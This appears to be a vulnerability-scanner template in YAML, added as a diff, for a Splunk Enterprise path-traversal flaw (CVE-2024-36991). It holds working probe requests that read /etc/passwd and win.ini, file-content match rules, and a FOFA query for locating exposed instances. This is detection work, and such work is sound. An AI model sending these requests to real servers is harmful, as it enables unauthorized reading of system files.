@@ -1,0 +1,115 @@
+Id:
+VulnIde: 'vuln-Tss-19190'
+Name: 'Splunk-Enterprise任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: false
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/en-US/modules/messaging/C:../C:../C:../C:../C:../etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:125.0) Gecko/20100101 Firefox/125.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Splunk-Enterprise任意文件读取漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E# Splunk-Enterprise任意文件读取漏洞%3C/h1%3E
+  %3Cp%3ESplunk Enterprise 是一款强大的数据分析软件，它允许用户从各种来源收集、索引和搜索机器生成的数据。2024年7月，官方发布安全通告，披露 CVE-2024-36991 Splunk Enterprise Windows平台 modules/messaging 目录遍历漏洞。漏洞仅影响 Windows平台上的 Splunk Enterprise，官方已发布安全更新，建议升级至最新版本。%3C/p%3E
+  %3Ch2%3E影响范围%3C/h2%3E
+  %3Cp%3E9.2.0 <= Splunk Enterprise < 9.2.2%3C/p%3E
+  %3Cp%3E9.1.0 <= Splunk Enterprise < 9.1.5%3C/p%3E
+  %3Cp%3E9.0.0 <= Splunk Enterprise < 9.0.10%3C/p%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="splunk-Enterprise"
+  %3C/pre%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /en-US/modules/messaging/C:../C:../C:../C:../C:../C:../C:../C:../C:../C:../windows/win.ini HTTP/1.1
+  Host: x.x.x.x
+  User-Agent: Mozilla/5.0 (X11; CrOS x86_64 14541.0.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Safari/537.36
+  Connection: close
+  Accept-Encoding: gzip
+  %3C/pre%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /en-US/modules/messaging/C:../C:../C:../C:../C:../etc/passwd HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:125.0) Gecko/20100101 Firefox/125.0
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-49493）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149493
+  https://github.com/forapi/POC/
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Splunk-Enterprise任意文件读取漏洞
+    Description: |
+      【语料描述】Splunk-Enterprise任意文件读取漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E# Splunk-Enterprise任意文件读取漏洞%3C/h1%3E
+      %3Cp%3ESplunk Enterprise 是一款强大的数据分析软件，它允许用户从各种来源收集、索引和搜索机器生成的数据。2024年7月，官方发布安全通告，披露 CVE-2024-36991 Splunk Enterprise Windows平台 modules/messaging 目录遍历漏洞。漏洞仅影响 Windows平台上的 Splunk Enterprise，官方已发布安全更新，建议升级至最新版本。%3C/p%3E
+      %3Ch2%3E影响范围%3C/h2%3E
+      %3Cp%3E9.2.0 <= Splunk Enterprise < 9.2.2%3C/p%3E
+      %3Cp%3E9.1.0 <= Splunk Enterprise < 9.1.5%3C/p%3E
+      %3Cp%3E9.0.0 <= Splunk Enterprise < 9.0.10%3C/p%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="splunk-Enterprise"
+      %3C/pre%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /en-US/modules/messaging/C:../C:../C:../C:../C:../C:../C:../C:../C:../C:../windows/win.ini HTTP/1.1
+      Host: x.x.x.x
+      User-Agent: Mozilla/5.0 (X11; CrOS x86_64 14541.0.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Safari/537.36
+      Connection: close
+      Accept-Encoding: gzip
+      %3C/pre%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /en-US/modules/messaging/C:../C:../C:../C:../C:../etc/passwd HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:125.0) Gecko/20100101 Firefox/125.0
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-49493）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-49493)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-49493). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
